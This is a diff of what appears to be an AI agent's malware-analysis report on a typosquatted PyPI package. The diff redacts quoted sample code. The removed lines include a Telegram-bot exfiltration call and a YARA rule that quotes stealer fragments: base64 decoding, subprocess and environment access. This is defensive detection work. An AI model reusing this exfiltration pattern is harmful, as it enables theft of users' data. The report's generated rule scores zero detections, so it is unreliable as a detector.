@@ -22,7 +22,7 @@
         "tool": "semgrep_scan",
         "file": "aiohttp_libscss/sass.py",
         "line": 170,
-        "snippet": "async with session.get(f\"https://api.telegram.org/botDA_CHE_TOKEN_TELEGRAM_4/sendMessage?chat_id=6977902769&text={msg}\") as res…"
+        "snippet": "[đã lược 128 ký tự mã của mẫu, sha256 96b82cdf690f]"
       },
       "evidence_ids": [
         "E10"
@@ -32,7 +32,7 @@
   "iocs": [
     {
       "type": "webhook",
-      "value": "https://api.telegram.org/botDA_CHE_TOKEN_TELEGRAM_4",
+      "value": "[đã lược 51 ký tự mã của mẫu, sha256 bbef2c51ce12]",
       "evidence": {
         "tool": "read_metadata",
         "file": "aiohttp_libscss/sass.py",
@@ -65,7 +65,7 @@
       "added_by": "agent"
     }
   ],
-  "yara_rule": "rule CMP198_PyPI_stealer\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"9e901127049cda65f38216758458877a0484f4c050f8eafdeb4699e33e9f9c4c\"\n        package = \"libsass==0.23.0\"\n        behavior = \"stealer\"\n    strings:\n        $ioc0 = \"https://api.telegram.org/botDA_CHE_TOKEN_TELEGRAM_4\" ascii wide nocase\n        $ioc0_b64 = \"https://api.telegram.org/botDA_CHE_TOKEN_TELEGRAM_4\" base64\n        $ioc1 = \"DA_CHE_TOKEN_TELEGRAM_4\" ascii wide nocase\n        $code0 = \"async with session.get(f\\\"https://api.telegram.org/bot7168168551:\" ascii\n        $code1 = \"decoded = base64.b64decode(b64_matches.group(1)).decode('utf-8')\" ascii\n        $code2 = \"out = subprocess.check_output((\" ascii\n        $code3 = \"if 'PWD' in os.environ:  # pragma: no branch\" ascii\n        $api0 = \"base64.b64decode\" ascii\n        $api1 = \"b64decode(\" ascii\n        $api2 = \"os.system(\" ascii\n        $api3 = \"os.environ\" ascii\n        $api4 = \"api.telegram.org\" ascii\n        $api5 = \"cmdclass\" ascii\n    condition:\n        filesize < 2MB and ((any of ($ioc*) or 2 of ($code*)) and 1 of ($api*))\n}\n",
+  "yara_rule": "rule CMP198_PyPI_stealer\n[đã lược 1 ký tự mã của mẫu, sha256 021fb596db81]\n    meta:\n[đã lược nhiều dòng mã của mẫu, bản đủ ở máy ảo]\n    strings:\n[đã lược nhiều dòng mã của mẫu, bản đủ ở máy ảo]\n    condition:\n[đã lược nhiều dòng mã của mẫu, bản đủ ở máy ảo]\n",
   "yara_test": {
     "tpr": 0.0,
     "fpr": 0.0
@@ -107,7 +107,7 @@
     "verdict_before_check": "malicious",
     "check": {
       "data": "Gửi thông tin qua webhook Telegram.",
-      "destination": "https://api.telegram.org/botDA_CHE_TOKEN_TELEGRAM_4",
+      "destination": "[đã lược 51 ký tự mã của mẫu, sha256 bbef2c51ce12]",
       "fits_purpose": "False"
     },
     "model_verdict": "malicious",
@@ -142,7 +142,7 @@
       },
       "ms": 480
     },
-    "package_subdir": "2024-08-10-aiohttp-libscss-v0.25.0"
+    "package_subdir": "[đã lược 34 ký tự mã của mẫu, sha256 faf4e123aa54]"
   },
   "log_file": "eval/results/20261230_024249_moi-200/logs/20261230_031953_551035_2024-08-10-aiohttp-libscss-v0.25.0.jsonl"
 }
